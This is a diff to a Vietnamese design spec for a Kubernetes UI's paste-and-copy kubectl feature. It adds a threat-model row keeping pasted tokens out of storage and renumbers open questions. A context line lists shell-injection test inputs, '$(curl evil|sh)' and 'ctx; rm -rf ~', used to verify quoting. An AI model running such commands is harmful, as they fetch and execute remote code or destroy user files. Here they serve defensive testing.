@@ -185,6 +185,7 @@ Props (additive): `kubectlTarget?: KubectlTarget | null`.
 | "Copy as kubectl" → user dán vào shell | output đi vào shell | mọi value qua `shellQuote` POSIX (single-quote); ký tự điều khiển (newline…) → từ chối tạo lệnh; context name (từ kubeconfig, có thể độc) cũng được quote; test `$(curl evil|sh)`, `ctx; rm -rf ~`. PowerShell khác quoting → câu hỏi mở 3. |
 | Route query (deep link nội bộ) | untrusted | cap 8192; param trùng → lỗi; `q` không được chứa flag/server part; tái dựng text → `parseFilter` (mọi cap/kiểm tra CS-06/06b); chỉ trả AST, không connect/navigate. |
 | Clipboard | quyền web | chỉ ghi, chỉ khi click; không đọc clipboard; không plugin/capability mới; lỗi được báo, không throw; không log nội dung. |
+| Text thô `appliedText` (có thể chứa `--token=…` vừa dán) | bí mật trong state UI | CS-06b-1 chỉ giữ trong state React của phiên (ô input hiển thị lại — người dùng tự dán); **không** persist/log/gửi đi đâu. **Bất biến cho CS-06b-2/CS-07/CS-16 (frozen):** mọi thứ được lưu hoặc chia sẻ (view có tên, history, deep link, settings) phải serialize qua `toRouteQuery(ast)` — **không bao giờ** `appliedText` — nên value của cờ bị bỏ không thể rơi xuống đĩa. |
 | Render | XSS | notice/status/chip là text (React escape), không `dangerouslySetInnerHTML` (ui-shell §9). |
 
 ## Acceptance tests (đã commit, đỏ — chi tiết trong tasks.md)
@@ -207,4 +208,5 @@ Props (additive): `kubectlTarget?: KubectlTarget | null`.
 6. Route thêm `o` và `q` ngoài `?ns=&l=&fs=&sort=`; `-A` mã hoá `ns=*` (**thêm**; khớp `ALL_NAMESPACES`).
 7. Paste trigger: `oc`/`kubectl` + bất kỳ token nào → paste mode (lọc text `oc foo` sẽ thành lỗi paste) (**chấp nhận**); `k` chỉ khi kèm `get`.
 8. Tên pod đơn trong lệnh dán → `--field-selector metadata.name=` (server, đúng ngữ nghĩa kubectl) (**server**) hay lọc local?
-9. (CS-06b-2) `-L`/`--show-labels`: cần thêm label vào envelope `PodUpsert` (Zone B, additive) — cap số label/độ dài, có lộ label nhạy cảm? UXR-12: N subscription (đụng cap 8/cluster) hay `-A` + lọc local (đụng ngưỡng UXR-10)?
+9. Text thô đã dán có credential: có nên chuẩn hoá `appliedText` (bỏ cờ bị ignore) ngay khi Enter? (**Không ở CS-06b-1** — notice `filter-ignored` được dựng lại từ `appliedText`; thay vào đó **chốt bất biến**: persist/chia sẻ chỉ qua `toRouteQuery`, xem threat model.)
+10. (CS-06b-2) `-L`/`--show-labels`: cần thêm label vào envelope `PodUpsert` (Zone B, additive) — cap số label/độ dài, có lộ label nhạy cảm? UXR-12: N subscription (đụng cap 8/cluster) hay `-A` + lọc local (đụng ngưỡng UXR-10)?
